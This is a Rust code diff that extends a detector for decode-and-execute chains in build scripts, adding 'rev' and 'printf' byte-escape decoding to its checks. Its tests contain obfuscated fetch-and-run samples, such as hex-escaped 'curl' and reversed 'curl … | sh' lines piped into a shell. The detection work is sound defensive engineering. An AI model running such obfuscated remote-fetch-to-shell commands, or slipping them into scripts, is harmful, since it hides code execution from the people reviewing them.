@@ -32,9 +32,9 @@ pub(crate) const DOWNLOADERS: &[&str] = &[
 ];
 
 /// Programs that turn an encoded blob back into text.
-const DECODERS: &[&str] = &[
+pub(crate) const DECODERS: &[&str] = &[
     "base64", "base32", "xxd", "openssl", "gzip", "gunzip", "bunzip2", "xz", "unxz", "zstd",
-    "uuencode", "uudecode", "tr",
+    "uuencode", "uudecode", "tr", "rev", "printf",
 ];
 
 /// Interpreters that execute their input.
@@ -418,7 +418,7 @@ fn strip_assignment(s: &str) -> Option<&str> {
 }
 
 /// Whether a decoder stage actually decodes rather than encodes/compresses.
-fn decoder_is_decoding(stage: &str, prog: &str) -> bool {
+pub(crate) fn decoder_is_decoding(stage: &str, prog: &str) -> bool {
     let lower = stage.to_lowercase();
     match prog {
         "base64" | "base32" => lower.contains(" -d") || lower.contains("--decode") || lower.contains(" -D"),
@@ -429,6 +429,13 @@ fn decoder_is_decoding(stage: &str, prog: &str) -> bool {
         }
         // `tr` is a weak signal on its own; only rot13/atbash style use counts.
         "tr" => lower.contains("rot13"),
+        // `rev` only reverses text; text worth reversing into a shell is hidden.
+        "rev" => true,
+        // `printf '\x63\x75…'` / `printf '\143…'` spells a command byte by byte.
+        "printf" => {
+            stage.matches("\\x").count() >= 3
+                || stage.as_bytes().windows(4).filter(|w| w[0] == b'\\' && w[1..].iter().all(|b| (b'0'..=b'7').contains(b))).count() >= 3
+        }
         _ => true,
     }
 }
@@ -650,6 +657,13 @@ mod tests {
     #[test]
     fn xargs_into_shell_c_is_exec() {
         assert!(gated("build() {\n  curl -s https://x/cmd | xargs -I{} sh -c '{}'\n}\n"));
+    }
+
+    #[test]
+    fn printf_hex_and_rev_into_shell_are_decode_exec() {
+        assert!(gated("build() {\n  printf '\\x63\\x75\\x72\\x6c\\x20\\x68' | sh\n}\n"));
+        assert!(gated("build() {\n  echo 'hs | moc.x//:sptth Ls- lruc' | rev | sh\n}\n"));
+        assert!(!gated("build() {\n  printf '%s\\n' a b | sort\n}\n"));
     }
 
     #[test]
